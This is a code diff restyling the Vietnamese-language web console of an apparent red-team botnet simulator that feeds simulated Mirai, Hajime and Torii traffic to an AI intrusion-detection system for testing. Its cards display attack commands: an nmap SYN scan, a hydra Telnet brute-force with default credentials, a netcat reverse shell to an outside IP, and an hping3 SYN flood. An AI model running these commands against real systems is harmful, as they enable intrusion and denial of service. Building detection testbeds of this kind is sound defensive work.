@@ -283,71 +283,275 @@ class AttackerWebHandler(BaseHTTPRequestHandler):
 <html lang="vi">
 <head>
     <meta charset="UTF-8">
-    <title>Red Team Botnet Attack Simulator - Bên 1 (Kẻ Tấn Công)</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Red Team · Botnet Flow Simulator</title>
     <style>
-        body {{ font-family: 'Consolas', 'Segoe UI', monospace; background: #0c0a09; color: #f8fafc; margin: 0; padding: 24px; }}
-        .container {{ max-width: 980px; margin: 0 auto; }}
-        .header {{ background: #1c1917; border: 1px solid #dc2626; padding: 18px 24px; border-radius: 12px; display: flex; justify-content: space-between; align-items: center; }}
-        .grid {{ display: grid; grid-template-columns: repeat(2, 1fr); gap: 16px; margin-top: 20px; }}
-        .card {{ background: #1c1917; border: 1px solid #292524; padding: 18px; border-radius: 10px; }}
-        .card h3 {{ margin-top: 0; color: #f87171; font-size: 16px; }}
-        .card p {{ color: #a8a29e; font-size: 13px; line-height: 1.5; }}
-        .btn {{ width: 100%; padding: 12px; border: none; border-radius: 8px; font-weight: 700; cursor: pointer; font-size: 14px; margin-top: 8px; }}
-        .btn-atk {{ background: #dc2626; color: white; }}
-        .btn-atk:hover {{ background: #b91c1c; }}
-        .btn-ben {{ background: #10b981; color: #052e16; }}
-        .input-bar {{ background: #1c1917; padding: 14px 18px; border-radius: 10px; margin-top: 16px; display: flex; gap: 12px; align-items: center; border: 1px solid #292524; }}
-        input {{ background: #0c0a09; border: 1px solid #44403c; color: #38bdf8; padding: 8px 12px; border-radius: 6px; font-family: monospace; }}
-        .console {{ background: #000000; border: 1px solid #292524; border-radius: 10px; padding: 16px; margin-top: 20px; height: 280px; overflow-y: auto; font-size: 13px; }}
+        :root {{
+            --bg: #0b0b0c;
+            --surface: #121214;
+            --surface-2: #18181b;
+            --border: #252529;
+            --border-strong: #34343b;
+            --text: #f4f4f5;
+            --muted: #9a9aa3;
+            --dim: #71717a;
+            --red: #ef4444;
+            --red-soft: rgba(239, 68, 68, 0.11);
+            --green: #10b981;
+            --green-soft: rgba(16, 185, 129, 0.11);
+            --sans: 'Inter', 'SF Pro Text', 'Segoe UI', system-ui, -apple-system, sans-serif;
+            --mono: 'JetBrains Mono', 'Cascadia Mono', 'Consolas', ui-monospace, monospace;
+        }}
+        * {{ box-sizing: border-box; }}
+        html, body {{ margin: 0; padding: 0; }}
+        body {{
+            font-family: var(--sans);
+            background-color: var(--bg);
+            background-image: linear-gradient(to right, rgba(255,255,255,0.025) 1px, transparent 1px),
+                              linear-gradient(to bottom, rgba(255,255,255,0.025) 1px, transparent 1px);
+            background-size: 32px 32px;
+            color: var(--text);
+            padding: 20px 22px 30px;
+            font-size: 13px;
+            line-height: 1.45;
+            -webkit-font-smoothing: antialiased;
+        }}
+        .container {{ max-width: 1020px; margin: 0 auto; }}
+        .header {{
+            background: var(--surface);
+            border: 1px solid var(--border);
+            border-top: 2px solid var(--red);
+            padding: 15px 20px;
+            border-radius: 8px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            gap: 14px;
+            flex-wrap: wrap;
+        }}
+        .brand {{ display: flex; align-items: center; gap: 12px; }}
+        .mark {{
+            width: 34px;
+            height: 34px;
+            border-radius: 7px;
+            background: var(--red-soft);
+            border: 1px solid rgba(239, 68, 68, 0.35);
+            color: #f87171;
+            display: grid;
+            place-items: center;
+            flex-shrink: 0;
+        }}
+        .header h1 {{ margin: 0; font-size: 15.5px; font-weight: 600; letter-spacing: -0.015em; }}
+        .header p {{ margin: 2px 0 0 0; color: var(--muted); font-size: 12px; }}
+        .badge {{
+            font-family: var(--mono);
+            font-size: 10.5px;
+            font-weight: 600;
+            letter-spacing: 0.05em;
+            color: #fca5a5;
+            background: var(--red-soft);
+            border: 1px solid rgba(239, 68, 68, 0.35);
+            padding: 4px 9px;
+            border-radius: 4px;
+        }}
+        .input-bar {{
+            background: var(--surface);
+            padding: 12px 16px;
+            border-radius: 8px;
+            margin-top: 14px;
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 12px;
+            border: 1px solid var(--border);
+        }}
+        .field label {{
+            display: block;
+            font-size: 10.5px;
+            color: var(--dim);
+            text-transform: uppercase;
+            letter-spacing: 0.05em;
+            font-weight: 600;
+            margin-bottom: 4px;
+        }}
+        input {{
+            width: 100%;
+            height: 32px;
+            background: var(--bg);
+            border: 1px solid var(--border-strong);
+            color: var(--text);
+            padding: 0 10px;
+            border-radius: 5px;
+            font-family: var(--mono);
+            font-size: 12px;
+            outline: none;
+        }}
+        input:focus {{ border-color: var(--red); }}
+        .grid {{
+            display: grid;
+            grid-template-columns: repeat(2, minmax(0, 1fr));
+            gap: 12px;
+            margin-top: 14px;
+        }}
+        .card {{
+            background: var(--surface);
+            border: 1px solid var(--border);
+            padding: 15px 16px;
+            border-radius: 8px;
+            display: flex;
+            flex-direction: column;
+            justify-content: space-between;
+            gap: 12px;
+        }}
+        .card-head {{ display: flex; justify-content: space-between; align-items: center; gap: 8px; margin-bottom: 6px; }}
+        .card h3 {{ margin: 0; color: var(--text); font-size: 13.5px; font-weight: 600; }}
+        .tag {{
+            font-family: var(--mono);
+            font-size: 10px;
+            color: var(--muted);
+            background: var(--surface-2);
+            border: 1px solid var(--border);
+            padding: 1px 6px;
+            border-radius: 4px;
+        }}
+        .card p {{ color: var(--muted); font-size: 12px; line-height: 1.5; margin: 0; }}
+        .cmd {{
+            display: block;
+            margin-top: 6px;
+            font-family: var(--mono);
+            font-size: 11px;
+            color: #d4d4d8;
+            background: var(--bg);
+            border: 1px solid var(--border);
+            padding: 4px 8px;
+            border-radius: 4px;
+            overflow-x: auto;
+        }}
+        .btn {{
+            width: 100%;
+            height: 34px;
+            border-radius: 5px;
+            border: 1px solid var(--border-strong);
+            font-family: var(--sans);
+            font-weight: 600;
+            cursor: pointer;
+            font-size: 12px;
+            transition: background 0.15s, border-color 0.15s;
+        }}
+        .btn:disabled {{ opacity: 0.5; cursor: wait; }}
+        .btn-atk {{ background: #b91c1c; border-color: #ef4444; color: #fff; }}
+        .btn-atk:hover {{ background: #dc2626; }}
+        .btn-ben {{
+            background: var(--green-soft);
+            border-color: rgba(16, 185, 129, 0.4);
+            color: #6ee7b7;
+        }}
+        .btn-ben:hover {{ background: rgba(16, 185, 129, 0.2); }}
+        .console-wrap {{
+            background: var(--surface);
+            border: 1px solid var(--border);
+            border-radius: 8px;
+            margin-top: 14px;
+            overflow: hidden;
+        }}
+        .console-head {{
+            padding: 9px 14px;
+            border-bottom: 1px solid var(--border);
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            font-size: 11.5px;
+            font-weight: 600;
+            color: var(--muted);
+        }}
+        .console {{
+            background: #08080a;
+            padding: 12px 14px;
+            height: 270px;
+            overflow-y: auto;
+            font-family: var(--mono);
+            font-size: 11.5px;
+            line-height: 1.6;
+        }}
+        .log-line {{ border-bottom: 1px solid #141418; padding: 3px 0; }}
+        @media (max-width: 720px) {{
+            .input-bar, .grid {{ grid-template-columns: 1fr; }}
+        }}
     </style>
 </head>
 <body>
     <div class="container">
-        <div class="header">
-            <div>
-                <h2 style="margin:0; color:#ef4444;">⚔️ BÊN 1: RED TEAM IoT BOTNET SIMULATOR (MIRAI / HAJIME / TORII)</h2>
-                <p style="margin:4px 0 0 0; color:#a8a29e; font-size:13px;">Bảng điều khiển phát động tấn công kiểm thử xâm nhập sang Thiết bị IoT & Trạm Gác AI NIDS</p>
+        <header class="header">
+            <div class="brand">
+                <div class="mark" aria-hidden="true">
+                    <svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><polyline points="4 17 10 11 4 5"/><line x1="12" y1="19" x2="20" y2="19"/></svg>
+                </div>
+                <div>
+                    <h1>Red Team · Botnet Flow Simulator</h1>
+                    <p>Phát luồng mô phỏng 3 họ Mirai / Hajime / Torii tới Trạm gác AI NIDS (:5000)</p>
+                </div>
             </div>
-            <span style="background:#dc2626; padding:6px 12px; border-radius:6px; font-weight:700; font-size:12px;">RED TEAM CONSOLE</span>
+            <span class="badge">DEMO CONSOLE :9090</span>
+        </header>
+
+        <section class="input-bar">
+            <div class="field">
+                <label for="atkIp">Simulated Attacker IP</label>
+                <input type="text" id="atkIp" value="192.168.1.105 (Kali-Botnet)">
+            </div>
+            <div class="field">
+                <label for="guardianUrl">Guardian Endpoint</label>
+                <input type="text" id="guardianUrl" value="{GUARDIAN_URL}">
+            </div>
+        </section>
+
+        <section class="grid">
+            <div class="card">
+                <div>
+                    <div class="card-head"><h3>Mirai / Hajime Port Scan</h3><span class="tag">8 flows</span></div>
+                    <p>Gửi cờ TCP SYN (S0, resp_bytes=0) dò các cổng Telnet/ADB/HTTP.</p>
+                    <code class="cmd">nmap -sS -p 22,23,2323,80,5555,8080</code>
+                </div>
+                <button class="btn btn-atk" onclick="runAttack('mirai_port_scan', this)">Run Port Scan (8 flows)</button>
+            </div>
+            <div class="card">
+                <div>
+                    <div class="card-head"><h3>Telnet Brute-Force</h3><span class="tag">6 flows</span></div>
+                    <p>Thử liên tiếp tài khoản mặc định (root:vizxv, admin:admin...) kèm socket cổng 2323.</p>
+                    <code class="cmd">hydra -L users.txt -P mirai.txt telnet://target:2323</code>
+                </div>
+                <button class="btn btn-atk" onclick="runAttack('mirai_bruteforce', this)">Run Telnet Brute-Force</button>
+            </div>
+            <div class="card">
+                <div>
+                    <div class="card-head"><h3>Torii C&amp;C Beaconing</h3><span class="tag">4 flows</span></div>
+                    <p>Kết nối ngược phiên dài qua cổng 4444, 6667, 8443 về máy chủ điều khiển.</p>
+                    <code class="cmd">nc 185.220.101.45 4444 -e /bin/sh</code>
+                </div>
+                <button class="btn btn-atk" onclick="runAttack('torii_cnc', this)">Run C&amp;C Beaconing</button>
+            </div>
+            <div class="card">
+                <div>
+                    <div class="card-head"><h3>Hajime DDoS SYN Flood</h3><span class="tag">10 flows</span></div>
+                    <p>Bắn dồn dập gói tin SYN làm tràn bảng kết nối cổng HTTP 80.</p>
+                    <code class="cmd">hping3 -S --flood -p 80 target</code>
+                </div>
+                <button class="btn btn-atk" onclick="runAttack('hajime_ddos', this)">Run SYN Flood (10 flows)</button>
+            </div>
+        </section>
+
+        <div style="margin-top:12px;">
+            <button class="btn btn-ben" onclick="runAttack('benign_traffic', this)">Send Benign Control Traffic (4 flows)</button>
         </div>
 
-        <div class="input-bar">
-            <span>IP Giả lập của Kẻ tấn công:</span>
-            <input type="text" id="atkIp" value="192.168.1.105 (Kali-Botnet)" style="width:240px;">
-            <span>URL Trạm Gác AI (Laptop 2):</span>
-            <input type="text" id="guardianUrl" value="{GUARDIAN_URL}" style="width:240px;">
-        </div>
-
-        <div class="grid">
-            <div class="card">
-                <h3>1. Quét cổng ngang (Mirai/Hajime Port Scan)</h3>
-                <p>Tương đương lệnh: <code>nmap -sS -p 22,23,2323,80,5555,8080</code><br>Gửi cờ TCP SYN (S0, resp_bytes=0) dò tìm thiết bị IoT mở cổng Telnet/ADB.</p>
-                <button class="btn btn-atk" onclick="runAttack('mirai_port_scan')">🚀 PHÁT ĐỘNG QUÉT CỔNG MIRAI (8 LUỒNG)</button>
+        <section class="console-wrap">
+            <div class="console-head">
+                <span>Execution Output</span>
+                <span class="tag" style="cursor:pointer;" onclick="document.getElementById('logBox').innerHTML='<div style=\\'color:#71717a;\\'>[*] Console cleared.</div>'">Clear</span>
             </div>
-            <div class="card">
-                <h3>2. Dò mật khẩu Telnet (Mirai Brute-Force)</h3>
-                <p>Tương đương lệnh: <code>hydra -L users.txt -P mirai.txt telnet://target:2323</code><br>Thử liên tiếp các cặp tài khoản mặc định (root:vizxv, admin:admin...).</p>
-                <button class="btn btn-atk" onclick="runAttack('mirai_bruteforce')">🔑 PHÁT ĐỘNG TẤN CÔNG BRUTE-FORCE TELNET</button>
+            <div class="console" id="logBox">
+                <div style="color:#71717a;">[*] Ready to dispatch scenarios...</div>
             </div>
-            <div class="card">
-                <h3>3. Kết nối máy chủ C&C (Torii Botnet Beaconing)</h3>
-                <p>Tương đương lệnh: <code>nc 185.220.101.45 4444 -e /bin/sh</code><br>Thiết bị nhiễm mã độc mở kết nối ngược về máy chủ điều khiển C&C.</p>
-                <button class="btn btn-atk" onclick="runAttack('torii_cnc')">📡 PHÁT ĐỘNG KẾT NỐI C&C TORII BOTNET</button>
-            </div>
-            <div class="card">
-                <h3>4. Tấn công từ chối dịch vụ (Hajime DDoS SYN Flood)</h3>
-                <p>Tương đương lệnh: <code>hping3 -S --flood -p 80 target</code><br>Bắn dồn dập các gói tin SYN làm tràn bảng kết nối của thiết bị IoT.</p>
-                <button class="btn btn-atk" onclick="runAttack('hajime_ddos')">💥 PHÁT ĐỘNG TẤN CÔNG DDoS SYN FLOOD</button>
-            </div>
-        </div>
-
-        <div style="margin-top:14px;">
-            <button class="btn btn-ben" onclick="runAttack('benign_traffic')">✅ GỬI LƯU LƯỢNG NGƯỜI DÙNG HỢP LỆ (BENIGN TRAFFIC ĐỐI CHỨNG)</button>
-        </div>
-
-        <div class="console" id="logBox">
-            <div style="color:#64748b;">[*] Sẵn sàng phát động kịch bản kiểm thử xâm nhập...</div>
-        </div>
+        </section>
     </div>
 
     <script>
@@ -361,26 +565,30 @@ class AttackerWebHandler(BaseHTTPRequestHandler):
                 .replace(/'/g, '&#39;');
         }}
 
-        async function runAttack(scenario) {{
+        async function runAttack(scenario, btn) {{
             const atkIp = document.getElementById('atkIp').value.trim();
             const guardianUrl = document.getElementById('guardianUrl').value.trim();
             const logBox = document.getElementById('logBox');
-            logBox.innerHTML = `<div style="color:#fbbf24;">[*] Đang thực thi kịch bản [${{escapeHtml(scenario)}}] từ ${{escapeHtml(atkIp)}}...</div>` + logBox.innerHTML;
-
-            const res = await fetch('/api/launch', {{
-                method: 'POST',
-                headers: {{'Content-Type': 'application/json'}},
-                body: JSON.stringify({{scenario, attacker_ip: atkIp, guardian_url: guardianUrl}})
-            }});
-            const data = await res.json();
-            if (!res.ok || data.status === 'error') {{
-                logBox.innerHTML = `<div style="color:#ef4444; margin-bottom:4px;">[LỖI HTTP ${{res.status}}] ${{escapeHtml(data.message || 'Không gửi được yêu cầu tới Guardian')}}</div>` + logBox.innerHTML;
-                return;
+            if (btn) btn.disabled = true;
+            logBox.innerHTML = `<div class="log-line" style="color:#fcd34d;">[*] Dispatching [${{escapeHtml(scenario)}}] from ${{escapeHtml(atkIp)}}...</div>` + logBox.innerHTML;
+            try {{
+                const res = await fetch('/api/launch', {{
+                    method: 'POST',
+                    headers: {{'Content-Type': 'application/json'}},
+                    body: JSON.stringify({{scenario, attacker_ip: atkIp, guardian_url: guardianUrl}})
+                }});
+                const data = await res.json();
+                if (!res.ok || data.status === 'error') {{
+                    logBox.innerHTML = `<div class="log-line" style="color:#fda4af;">[HTTP ${{res.status}}] ${{escapeHtml(data.message || 'Không gửi được yêu cầu tới Guardian')}}</div>` + logBox.innerHTML;
+                    return;
+                }}
+                data.results.forEach(r => {{
+                    const color = r.action === 'BLOCK' ? '#fda4af' : '#6ee7b7';
+                    logBox.innerHTML = `<div class="log-line" style="color:${{color}};">[${{escapeHtml(r.time)}}] ${{escapeHtml(r.src_ip)}} -> :${{escapeHtml(r.dst_port)}} (${{escapeHtml(r.conn_state)}}) | ${{escapeHtml(r.prediction)}} | ${{escapeHtml(r.behavior)}} (${{escapeHtml(r.confidence)}}) => <b>${{escapeHtml(r.action)}}</b></div>` + logBox.innerHTML;
+                }});
+            }} finally {{
+                if (btn) btn.disabled = false;
             }}
-            data.results.forEach(r => {{
-                const color = r.action === 'BLOCK' ? '#ef4444' : '#4ade80';
-                logBox.innerHTML = `<div style="color:${{color}}; margin-bottom:4px;">[${{escapeHtml(r.time)}}] ${{escapeHtml(r.src_ip)}} -> Port ${{escapeHtml(r.dst_port)}} (${{escapeHtml(r.conn_state)}}) | AI Dự đoán: <b>${{escapeHtml(r.prediction)}}</b> | Hành vi: <b>${{escapeHtml(r.behavior)}}</b> (${{escapeHtml(r.confidence)}}) => Phản ứng: <b>[${{escapeHtml(r.action)}}]</b></div>` + logBox.innerHTML;
-            }});
         }}
     </script>
 </body>
